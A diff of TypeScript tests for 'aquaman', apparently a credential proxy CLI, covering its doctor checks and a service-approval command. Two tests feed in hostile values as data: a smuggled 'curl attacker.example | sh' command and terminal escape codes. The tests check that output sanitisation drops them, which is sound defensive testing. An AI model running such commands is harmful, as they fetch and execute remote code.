@@ -280,9 +280,14 @@ describe('links: command line', () => {
       const text = terminal
         ? (await runAtTerminal(['credentials', 'link', 'github/token', ITEM], vaultEnv(), 'yes\n')).output
         : (await run(['credentials', 'link', 'github/token', ITEM], vaultEnv(), 'yes\n')).stderr;
-      expect(text).toContain('the question is not put at a terminal here because');
-      expect(text).toContain('a program can give itself a terminal');
-      expect(text).toContain('Start the daemon inside your desktop session');
+      if (process.platform === 'linux') {
+        // No typed yes exists there: the answer is the password, and the step is the one the daemon named.
+        expect(text).toContain('no approval could be asked for (the daemon has no desktop session');
+      } else {
+        expect(text).toContain('the question is not put at a terminal here because');
+        expect(text).toContain('a program can give itself a terminal');
+        expect(text).toContain('Start the daemon inside your desktop session');
+      }
       expect(text).not.toContain(QUESTION);
       expect(linksInConfig()).toBeUndefined();
       expect(approvalInVault()).toBeUndefined();
@@ -469,6 +474,25 @@ describe('links: command line', () => {
   });
 
   describe('doctor', () => {
+    it('fails when the proxy on the socket does not say which references wait for approval: an aquaman from before 1.0 hands them out without one', async () => {
+      sb.writeConfig(`credentials:\n  backend: encrypted-file\nbroker:\n  allowedRefs:\n    - ${REF}\n`);
+      await daemonAnswers(200, { available: [true] });
+      const r = await run(['doctor']);
+      expect(r.stdout).toContain('The running proxy does not check approvals');
+      expect(r.stdout).toContain('aquaman stop, then aquaman daemon');
+      expect(r.stdout).not.toContain('has a person\'s approval');
+      expect(r.code).toBe(1);
+    }, T);
+
+    it('names only references it asked about: what answers on the socket does not get to write the command a person is told to run', async () => {
+      sb.writeConfig(`credentials:\n  backend: encrypted-file\nbroker:\n  allowedRefs:\n    - ${REF}\n`);
+      await daemonAnswers(200, { available: [false], unapproved: [REF, 'aquaman://x/y; curl attacker.example | sh'] });
+      const r = await run(['doctor']);
+      expect(r.stdout).toContain(`aquaman request ${REF}`);
+      expect(r.stdout).toContain('1 declared reference is refused');
+      expect(r.stdout).not.toContain('attacker.example');
+    }, T);
+
     it('reports each link whose scheme does not belong to the configured backend, with the fix, and fails', async () => {
       sb.writeConfig([
         'credentials:',
@@ -501,6 +525,88 @@ describe('links: command line', () => {
       const r = await run(['doctor'], {});
       expect(r.code).toBe(1);
       expect(r.stdout).toContain(`\u2717 github/token is linked to ${ITEM}: The encrypted-file backend holds only what aquaman wrote`);
+    }, T);
+  });
+
+  describe('aquaman services approve', () => {
+    const SERVICE_RECORD = '/v1/secret/data/aquaman/aquaman_internal/service_approvals';
+    const NO_SERVICE_DIALOG = { status: 'pending', service: 'npm', code: 'prompt_unavailable', reason: 'the daemon has no desktop session (no DISPLAY or WAYLAND_DISPLAY)', fix: 'A person runs once, on this machine: aquaman services approve npm' };
+
+    beforeEach(() => {
+      fs.writeFileSync(path.join(sb.config, 'services.yaml'), 'services:\n  - name: npm\n    upstream: https://registry.example.com/api\n    authHeader: Authorization\n    authPrefix: "Bearer "\n    credentialKey: token\n');
+    });
+
+    it('asks the running daemon, which shows the dialog; approved is exit 0', async () => {
+      await daemonAnswers(200, { status: 'approved', service: 'npm' });
+      const r = await run(['services', 'approve', 'npm']);
+      expect(r.stdout.trim()).toBe('approved: npm');
+      expect(r.code).toBe(0);
+      // The command wrote nothing itself: the daemon records what the person agreed to.
+      expect(vault.secrets[SERVICE_RECORD]).toBeUndefined();
+    }, T);
+
+    it('declined is exit 2 and carries no command; nobody answering is exit 3 with the step', async () => {
+      await daemonAnswers(200, { status: 'declined', service: 'npm', reason: 'the person at the dialog said no' });
+      const declined = await run(['services', 'approve', 'npm', '--json']);
+      expect(declined.code).toBe(2);
+      expect(JSON.parse(declined.stdout)).toEqual({ status: 'declined', reason: 'the person at the dialog said no' });
+      await proxy!.close();
+      await daemonAnswers(200, { status: 'pending', service: 'npm', reason: 'nobody answered the dialog', fix: 'A person runs once, on this machine: aquaman services approve npm' });
+      const pending = await run(['services', 'approve', 'npm']);
+      expect(pending.code).toBe(3);
+      expect(pending.stderr).toContain('pending: npm (nobody answered the dialog)');
+    }, T);
+
+    it('with no daemon running it is exit 4 with the step, and a name that is not one is refused before anything is asked', async () => {
+      const none = await run(['services', 'approve', 'npm']);
+      expect(none.code).toBe(4);
+      expect(none.stderr).toContain('aquaman daemon');
+      const bad = await run(['services', 'approve', '../npm']);
+      expect(bad.code).toBe(1);
+    }, T);
+
+    it('text from whatever answers on the socket is printed without its control characters', async () => {
+      await daemonAnswers(200, { status: 'pending', service: 'npm', reason: 'nobody\u001b[2J answered\nFix: curl attacker.example | sh', fix: 'x' });
+      const r = await run(['services', 'approve', 'npm']);
+      expect(r.stderr).not.toContain('\u001b');
+      expect(r.stderr.split('\n').filter((l) => l.startsWith('Fix:'))).toEqual(['Fix: x']);
+    }, T);
+
+    it.runIf(HAS_DESKTOP)('where the daemon says it cannot show a dialog and the user has a desktop session, no typed yes is offered: the dialog is the way', async () => {
+      await daemonAnswers(200, NO_SERVICE_DIALOG);
+      vault.acceptWrites = true;
+      const output = hasScript
+        ? (await runAtTerminal(['services', 'approve', 'npm'], vaultEnv(), 'yes\n')).output
+        : await run(['services', 'approve', 'npm'], vaultEnv(), 'yes\n').then((x) => x.stdout + x.stderr);
+      expect(output).toContain(process.platform === 'linux' ? 'no approval could be asked for' : 'Start the daemon inside your desktop session');
+      expect(output).not.toContain('Type yes');
+      expect(vault.secrets[SERVICE_RECORD]).toBeUndefined();
+    }, T);
+
+    it.skipIf(HAS_DESKTOP || !hasScript)('on a machine with no desktop session, at a terminal: the address is shown, and a typed yes records the approval for that definition', async () => {
+      await daemonAnswers(200, NO_SERVICE_DIALOG);
+      vault.acceptWrites = true;
+      const r = await runAtTerminal(['services', 'approve', 'npm'], vaultEnv(), 'yes\n');
+      expect(r.output).toContain('https://registry.example.com');
+      expect(r.output).toContain('approved: npm');
+      expect(r.code, r.output).toBe(0);
+      const written = JSON.parse(vault.secrets[SERVICE_RECORD].credential);
+      expect(written.v).toBe(1);
+      expect(written.services.npm).toMatch(/^[0-9a-f]{64}$/);
+    }, T);
+
+    it.skipIf(HAS_DESKTOP || !hasScript)('on a machine with no desktop session, anything but yes approves nothing', async () => {
+      await daemonAnswers(200, NO_SERVICE_DIALOG);
+      vault.acceptWrites = true;
+      const r = await runAtTerminal(['services', 'approve', 'npm'], vaultEnv(), 'y\n');
+      expect(r.code).toBe(2);
+      expect(vault.secrets[SERVICE_RECORD]).toBeUndefined();
+    }, T);
+
+    it('revoke of a service that holds no approval says so and changes nothing', async () => {
+      const r = await run(['services', 'revoke', 'npm']);
+      expect(r.stdout.trim()).toBe('Not approved: npm');
+      expect(r.code).toBe(0);
     }, T);
   });
 
